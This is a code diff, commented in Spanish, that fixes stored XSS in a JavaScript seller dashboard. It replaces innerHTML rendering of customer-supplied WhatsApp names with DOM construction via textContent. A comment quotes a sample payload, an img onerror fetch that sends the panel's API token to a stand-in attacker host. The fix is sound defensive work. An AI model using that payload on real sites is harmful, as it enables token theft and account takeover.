@@ -97,23 +97,47 @@ async function cargar() {
   }
 }
 
+// Todo lo que se pinta acá viene de datos que ESCRIBE EL CLIENTE por chat:
+// `p.cliente` es cliente.nombre, texto crudo de WhatsApp (ver flujo.py,
+// gate_registro), y `p.detalle` sale de los nombres de producto. Con innerHTML
+// eso era XSS almacenado: bastaba que alguien se "llamara"
+//   <img src=x onerror="fetch('https://evil.tld/?t='+localStorage.panel_token)">
+// para que el navegador del vendedor le entregara el API_TOKEN — el mismo que
+// abre /pagos/aprobar, /admin/pedidos y /admin/fichas. Por eso todo el nodo se
+// construye con createElement + textContent, y el botón con addEventListener:
+// ni una sola interpolación de datos dentro de HTML.
+function elem(tag, clase, texto) {
+  const e = document.createElement(tag);
+  if (clase) e.className = clase;
+  if (texto !== undefined && texto !== null) e.textContent = String(texto);
+  return e;
+}
+
 function pintar(pedidos) {
   const lista = document.getElementById("lista");
+  lista.replaceChildren();
   if (!pedidos.length) {
-    lista.innerHTML = '<p class="vacio">No hay pagos por aprobar.</p>';
+    lista.appendChild(elem("p", "vacio", "No hay pagos por aprobar."));
     return;
   }
-  lista.innerHTML = pedidos.map(p => {
+  for (const p of pedidos) {
     const clase = p.estado === "PAGO_EN_REVISION" ? "rev" : "pend";
     const etq = p.estado === "PAGO_EN_REVISION" ? "pago recibido" : "esperando pago";
-    return `<div class="card">
-      <h2>${p.cliente}<span class="estado ${clase}">${etq}</span></h2>
-      <p class="meta">${p.pedido_id} · ${p.telefono}</p>
-      <p class="lineas">${p.detalle}</p>
-      <p class="total">Total ${p.moneda}${p.total}</p>
-      <button class="aprobar" onclick="aprobar('${p.pedido_id}', this)">✅ Aprobar y facturar</button>
-    </div>`;
-  }).join("");
+
+    const card = elem("div", "card");
+    const h2 = elem("h2", null, p.cliente);
+    h2.appendChild(elem("span", "estado " + clase, etq));
+    card.appendChild(h2);
+    card.appendChild(elem("p", "meta", `${p.pedido_id} · ${p.telefono}`));
+    card.appendChild(elem("p", "lineas", p.detalle));
+    card.appendChild(elem("p", "total", `Total ${p.moneda}${p.total}`));
+
+    const btn = elem("button", "aprobar", "✅ Aprobar y facturar");
+    btn.addEventListener("click", () => aprobar(p.pedido_id, btn));
+    card.appendChild(btn);
+
+    lista.appendChild(card);
+  }
 }
 
 async function aprobar(pedidoId, btn) {
